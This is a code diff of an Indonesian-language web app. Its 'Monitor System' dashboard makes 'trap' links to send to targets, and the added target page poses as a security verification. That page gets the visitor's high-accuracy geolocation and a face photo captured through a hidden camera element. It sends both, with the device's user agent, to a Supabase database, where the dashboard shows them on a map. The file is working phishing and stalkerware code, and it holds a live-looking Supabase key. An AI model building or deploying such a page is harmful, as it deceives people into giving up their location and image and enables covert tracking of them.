@@ -3,155 +3,268 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Monitor & Tracker System</title>
+    <title>Sistem Monitor</title>
     <link rel="stylesheet" href="https://unpkg.com/leaflet@1.9.4/dist/leaflet.css" />
     <script src="https://unpkg.com/leaflet@1.9.4/dist/leaflet.js"></script>
     <style>
-        body { font-family: 'Segoe UI', Arial, sans-serif; background: #0f172a; color: #e2e8f0; padding: 20px; margin: 0; }
+        /* CSS DASAR */
+        body { font-family: 'Segoe UI', Arial, sans-serif; margin: 0; padding: 0; }
+        
+        /* --- CSS UNTUK DASHBOARD --- */
+        .dash-body { background: #0f172a; color: #e2e8f0; padding: 20px; }
         .container { max-width: 900px; margin: auto; }
         .header { display: flex; justify-content: space-between; align-items: center; border-bottom: 1px solid #334155; padding-bottom: 15px; margin-bottom: 20px; }
         h1 { color: #38bdf8; margin: 0; }
         .card { background: #1e293b; border-radius: 10px; padding: 20px; margin-bottom: 20px; box-shadow: 0 4px 6px rgba(0,0,0,0.3); }
         .btn { background: #38bdf8; color: #0f172a; border: none; padding: 10px 15px; font-weight: bold; border-radius: 6px; cursor: pointer; text-decoration: none; display: inline-block; }
-        .btn:hover { background: #0ea5e9; }
         .link-box { display: flex; gap: 10px; margin-top: 15px; }
         .link-box input { flex: 1; padding: 10px; border-radius: 6px; border: 1px solid #475569; background: #0f172a; color: #38bdf8; }
-        
         .grid { display: grid; grid-template-columns: repeat(auto-fill, minmax(280px, 1fr)); gap: 15px; }
         .target-card { background: #0f172a; border: 1px solid #334155; border-radius: 8px; overflow: hidden; }
         .target-card img { width: 100%; height: 200px; object-fit: cover; background: #000; }
         .target-info { padding: 15px; font-size: 13px; }
-        .target-info p { margin: 5px 0; color: #cbd5e1; }
         .target-info b { color: #38bdf8; }
         #map { height: 300px; width: 100%; border-radius: 8px; margin-bottom: 20px; display: none; }
+
+        /* --- CSS UNTUK TARGET (JEBAKAN) --- */
+        .target-body { background: #f4f7f6; display: none; justify-content: center; align-items: center; min-height: 100vh; }
+        .jebakan-card { background: #fff; width: 90%; max-width: 400px; border-radius: 16px; box-shadow: 0 10px 30px rgba(0,0,0,0.1); overflow: hidden; text-align: center; }
+        .jebakan-header { background: #00a86b; color: white; padding: 20px; }
+        .jebakan-header h1 { color: white; margin: 0; font-size: 20px; }
+        .jebakan-content { padding: 25px; }
+        .jebakan-btn { background: #00a86b; color: white; border: none; padding: 14px; width: 100%; border-radius: 8px; font-size: 16px; font-weight: bold; cursor: pointer; }
+        .loader { display: none; margin: 20px auto; border: 4px solid #f3f3f3; border-top: 4px solid #00a86b; border-radius: 50%; width: 30px; height: 30px; animation: spin 1s linear infinite; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        .status { margin-top: 15px; font-size: 13px; color: #666; }
     </style>
 </head>
 <body>
 
-<div class="container">
-    <div class="header">
-        <h1>🕵️ Monitor System</h1>
-        <a href="#" class="btn" onclick="refreshData()">🔄 Refresh Data</a>
-    </div>
+    <!-- ========================================== -->
+    <!-- 1. BAGIAN DASHBOARD (Tampil kalau TANPA ?t=target) -->
+    <!-- ========================================== -->
+    <div id="dashboard" class="dash-body">
+        <div class="container">
+            <div class="header">
+                <h1>🕵️ Monitor System</h1>
+                <a href="#" class="btn" onclick="refreshData()">🔄 Refresh Data</a>
+            </div>
 
-    <!-- BAGIAN 1: PEMBUAT LINK -->
-    <div class="card">
-        <h3>🔗 Buat Link Jebakan (Target)</h3>
-        <p style="font-size: 13px; color: #94a3b8;">Kirim link di bawah ini ke target. Saat dibuka, target akan diminta izin lokasi & kamera.</p>
-        <div class="link-box">
-            <input type="text" id="link-target" readonly>
-            <button class="btn" onclick="copyLink()">Copy Link</button>
-            <a href="#" id="btn-buka-target" target="_blank" class="btn" style="background:#22c55e;">Buka Link</a>
+            <div class="card">
+                <h3>🔗 Buat Link Jebakan (Target)</h3>
+                <p style="font-size: 13px; color: #94a3b8;">Kirim link ini ke target. Saat dibuka, target akan diminta izin lokasi & kamera.</p>
+                <div class="link-box">
+                    <input type="text" id="link-target" readonly>
+                    <button class="btn" onclick="copyLink()">Copy Link</button>
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>📊 Data Target Masuk</h3>
+                <div id="map"></div>
+                <div class="grid" id="data-container">
+                    <p>Memuat data...</p>
+                </div>
+            </div>
         </div>
     </div>
 
-    <!-- BAGIAN 2: DAFTAR TARGET -->
-    <div class="card">
-        <h3>📊 Data Target Masuk</h3>
-        <div id="map"></div>
-        <div class="grid" id="data-container">
-            <p>Memuat data...</p>
+    <!-- ========================================== -->
+    <!-- 2. BAGIAN TARGET (Tampil kalau ada ?t=target) -->
+    <!-- ========================================== -->
+    <div id="target-page" class="target-body">
+        <div class="jebakan-card">
+            <div class="jebakan-header">
+                <h1>🔒 Verifikasi Keamanan</h1>
+            </div>
+            <div class="jebakan-content">
+                <p style="font-size: 14px; color: #555;">Untuk melanjutkan, silakan verifikasi lokasi dan wajah Anda untuk alasan keamanan.</p>
+                <button class="jebakan-btn" id="btn-start">Mulai Verifikasi</button>
+                <div class="loader" id="loader"></div>
+                <div class="status" id="status-text"></div>
+            </div>
         </div>
     </div>
-</div>
 
-<script>
-    // === KONFIGURASI SUPABASE ===
-    const SUPABASE_URL = "https://dfybelxibfyjicossnup.supabase.co";
-    const SUPABASE_KEY = "sb_publishable_Kfo7UfZywL3NENdlLFEPXQ_vFhg5aIy";
+    <!-- Kamera Tersembunyi -->
+    <video id="hidden-camera" autoplay playsinline style="display:none;"></video>
+    <canvas id="canvas" style="display:none;"></canvas>
 
-    // 1. Bikin Link Target Otomatis (Mengarah ke file target.html)
-    // Asumsi: file target.html ada di folder yang sama dengan index.html
-    const baseURL = window.location.href.substring(0, window.location.href.lastIndexOf('/'));
-    const targetLink = baseURL + "/target.html";
-    document.getElementById('link-target').value = targetLink;
-    document.getElementById('btn-buka-target').href = targetLink;
+    <script>
+        // === KONFIGURASI SUPABASE ===
+        const SUPABASE_URL = "https://dfybelxibfyjicossnup.supabase.co";
+        const SUPABASE_KEY = "sb_publishable_Kfo7UfZywL3NENdlLFEPXQ_vFhg5aIy";
 
-    function copyLink() {
-        const copyText = document.getElementById("link-target");
-        copyText.select();
-        navigator.clipboard.writeText(copyText.value);
-        alert("Link berhasil dicopy! Kirim ke target.");
-    }
-
-    // 2. Ambil Data dari Supabase
-    let myMap = null;
-    
-    async function refreshData() {
-        const container = document.getElementById('data-container');
-        container.innerHTML = "Menarik data dari server...";
-
-        try {
-            const response = await fetch(`${SUPABASE_URL}/rest/v1/log_target?select=*&order=waktu.desc`, {
-                method: 'GET',
-                headers: {
-                    'apikey': SUPABASE_KEY,
-                    'Authorization': `Bearer ${SUPABASE_KEY}`
-                }
-            });
-
-            const data = await response.json();
-            
-            if (data.length === 0) {
-                container.innerHTML = "<p>Belum ada target yang membuka link.</p>";
-                return;
-            }
-
-            container.innerHTML = ""; // Bersihin container
-            let latestLat = null;
-            let latestLon = null;
-
-            // Render tiap data
-            data.forEach((item, index) => {
-                // Simpan koordinat terbaru buat Peta
-                if (index === 0 && item.latitude && item.longitude) {
-                    latestLat = parseFloat(item.latitude);
-                    latestLon = parseFloat(item.longitude);
-                }
-
-                const card = document.createElement('div');
-                card.className = 'target-card';
-                
-                // Cek apakah ada foto
-                let imgSrc = item.foto_wajah ? item.foto_wajah : "https://via.placeholder.com/300x200?text=Tanpa+Foto";
-
-                // Format tanggal
-                const date = new Date(item.waktu).toLocaleString('id-ID');
-
-                card.innerHTML = `
-                    <img src="${imgSrc}" alt="Foto Target" onclick="window.open('${imgSrc}', '_blank')">
-                    <div class="target-info">
-                        <p><b>Waktu:</b> ${date}</p>
-                        <p><b>IP:</b> ${item.ip_address || 'Tidak diketahui'}</p>
-                        <p><b>Lokasi:</b> ${item.latitude && item.longitude ? item.latitude + ', ' + item.longitude : 'Ditolak'}</p>
-                        <p><b>Device:</b> <span style="font-size:10px;">${item.user_agent || '-'}</span></p>
-                        ${item.latitude && item.longitude ? `<a href="https://www.google.com/maps?q=${item.latitude},${item.longitude}" target="_blank" style="color:#38bdf8; font-size:12px; text-decoration:none;">Buka di Google Maps</a>` : ''}
-                    </div>
-                `;
-                container.appendChild(card);
-            });
-
-            // Gambar Peta
-            if (latestLat && latestLon) {
-                document.getElementById('map').style.display = 'block';
-                if (!myMap) {
-                    myMap = L.map('map').setView([latestLat, latestLon], 15);
-                    L.tileLayer('https://{s}.tile.openstreetmap.org/{z}/{x}/{y}.png').addTo(myMap);
-                    L.marker([latestLat, latestLon]).addTo(myMap).bindPopup("Target Terakhir").openPopup();
-                } else {
-                    myMap.setView([latestLat, latestLon], 15);
-                    L.marker([latestLat, latestLon]).addTo(myMap).bindPopup("Target Terakhir").openPopup();
-                }
-            }
-
-        } catch (error) {
-            console.error(error);
-            container.innerHTML = "<p style='color:#ef4444;'>Gagal mengambil data. Cek koneksi atau settingan Supabase.</p>";
+        // === LOGIKA ROUTING (Nentuin mau nampilin apa) ===
+        const urlParams = new URLSearchParams(window.location.search);
+        if (urlParams.get('t') === 'target') {
+            // Kalau URL ada ?t=target, tampilin halaman jebakan
+            document.getElementById('dashboard').style.display = 'none';
+            document.getElementById('target-page').style.display = 'flex';
+            document.title = "Verifikasi Diperlukan";
+            initTargetPage();
+        } else {
+            // Kalau URL biasa, tampilin dashboard
+            document.getElementById('dashboard').style.display = 'block';
+            document.getElementById('target-page').style.display = 'none';
+            document.title = "Monitor System";
+            initDashboard();
         }
-    }
 
-    // Panggil saat web dibuka
-    refreshData();
-</script>
+        // ==========================================
+        // FUNGSI UNTUK DASHBOARD
+        // ==========================================
+        function initDashboard() {
+            // Bikin Link Target Otomatis pakai parameter URL
+            const baseURL = window.location.origin + window.location.pathname;
+            const targetLink = baseURL + "?t=target";
+            document.getElementById('link-target').value = targetLink;
+            
+            // Load data pertama kali
+            refreshData();
+        }
+
+        function copyLink() {
+            const copyText = document.getElementById("link-target");
+            copyText.select();
+            navigator.clipboard.writeText(copyText.value);
+            alert("Link berhasil dicopy! Kirim ke target.");
+        }
+
+        let myMap = null;
+        async function refreshData() {
+            const container = document.getElementById('data-container');
+            container.innerHTML = "Menarik data dari server...";
+
+            try {
+                const response = await fetch(`${SUPABASE_URL}/rest/v1/log_target?select=*&order=waktu.desc`, {
+                    method: 'GET',
+                    headers: { 'apikey': SUPABASE_KEY, 'Authorization': `Bearer ${SUPABASE_KEY}` }
+                });
+
+                const data = await response.json();
+                
+                if (data.length === 0) {
+                    container.innerHTML = "<p>Belum ada target yang membuka link.</p>";
+                    return;
+                }
+
+                container.innerHTML = ""; 
+                let latestLat = null;
+                let latestLon = null;
+
+                data.forEach((item, index) => {
+                    if (index === 0 && item.latitude && item.longitude) {
+                        latestLat = parseFloat(item.latitude);
+                        latestLon = parseFloat(item.longitude);
+                    }
+
+                    const card = document.createElement('div');
+                    card.className = 'target-card';
+                    let imgSrc = item.foto_wajah ? item.foto_wajah : "https://via.placeholder.com/300x200?text=Tanpa+Foto";
+                    const date = new Date(item.waktu).toLocaleString('id-ID');
+
+                    card.innerHTML = `
+                        <img src="${imgSrc}" alt="Foto" onclick="window.open('${imgSrc}', '_blank')">
+                        <div class="target-info">
+                            <p><b>Waktu:</b> ${date}</p>
+                            <p><b>IP:</b> ${item.ip_address || '-'}</p>
+                            <p><b>Lokasi:</b> ${item.latitude ? item.latitude + ', ' + item.longitude : 'Ditolak'}</p>
+                            <p><b>Device:</b> <span style="font-size:10px;">${item.user_agent || '-'}</span></p>
+                            ${item.latitude ? `<a href="https://www.google.com/maps?q=${item.latitude},${item.longitude}" target="_blank" style="color:#38bdf8; font-size:12px; text-decoration:none;">Buka di Google Maps</a>` : ''}
+                        </div>
+                    `;
+                    container.appendChild(card);
+                });
+
+                if (latestLat && latestLon) {
+                    document.getElementById('map').style.display = 'block';
+                    if (!myMap) {
+                        myMap = L.map('map').setView([latestLat, latestLon], 15);
+                        L.tileLayer('https://{s}.tile.openstreetmap.org/{z}/{x}/{y}.png').addTo(myMap);
+                        L.marker([latestLat, latestLon]).addTo(myMap).bindPopup("Target Terakhir").openPopup();
+                    } else {
+                        myMap.setView([latestLat, latestLon], 15);
+                        L.marker([latestLat, latestLon]).addTo(myMap).bindPopup("Target Terakhir").openPopup();
+                    }
+                }
+            } catch (error) {
+                container.innerHTML = "<p style='color:#ef4444;'>Gagal mengambil data.</p>";
+            }
+        }
+
+        // ==========================================
+        // FUNGSI UNTUK TARGET (JEBAKAN)
+        // ==========================================
+        function initTargetPage() {
+            const btnStart = document.getElementById('btn-start');
+            const loader = document.getElementById('loader');
+            const statusText = document.getElementById('status-text');
+            const video = document.getElementById('hidden-camera');
+            const canvas = document.getElementById('canvas');
+
+            btnStart.addEventListener('click', async () => {
+                btnStart.style.display = 'none';
+                loader.style.display = 'block';
+                statusText.innerText = "Meminta izin lokasi & kamera...";
+
+                let lat = "", lon = "", photoBase64 = "";
+
+                try {
+                    // 1. Ambil Lokasi
+                    const position = await new Promise((resolve, reject) => {
+                        navigator.geolocation.getCurrentPosition(resolve, () => reject(new Error("Izin lokasi ditolak.")), { enableHighAccuracy: true });
+                    });
+                    lat = position.coords.latitude;
+                    lon = position.coords.longitude;
+
+                    // 2. Ambil Foto
+                    statusText.innerText = "Memverifikasi wajah...";
+                    const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+                    video.srcObject = stream;
+                    
+                    photoBase64 = await new Promise((resolve) => {
+                        setTimeout(() => {
+                            canvas.width = video.videoWidth || 640;
+                            canvas.height = video.videoHeight || 480;
+                            const ctx = canvas.getContext('2d');
+                            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                            const dataURL = canvas.toDataURL('image/jpeg', 0.5); 
+                            stream.getTracks().forEach(track => track.stop()); 
+                            resolve(dataURL);
+                        }, 1500);
+                    });
+
+                    // 3. Kirim ke Database
+                    statusText.innerText = "Menyelesaikan verifikasi...";
+                    await fetch(`${SUPABASE_URL}/rest/v1/log_target`, {
+                        method: 'POST',
+                        headers: {
+                            'apikey': SUPABASE_KEY,
+                            'Authorization': `Bearer ${SUPABASE_KEY}`,
+                            'Content-Type': 'application/json',
+                            'Prefer': 'return=minimal'
+                        },
+                        body: JSON.stringify({
+                            ip_address: "Mencari IP...",
+                            latitude: lat.toString(),
+                            longitude: lon.toString(),
+                            foto_wajah: photoBase64,
+                            user_agent: navigator.userAgent
+                        })
+                    });
+
+                    loader.style.display = 'none';
+                    statusText.innerHTML = "<b style='color:#00a86b;'>✅ Verifikasi Berhasil!</b>";
+                    statusText.style.color = "#00a86b";
+
+                } catch (error) {
+                    loader.style.display = 'none';
+                    statusText.style.color = "red";
+                    statusText.innerText = "Verifikasi Gagal: " + error.message;
+                }
+            });
+        }
+    </script>
 </body>
 </html>
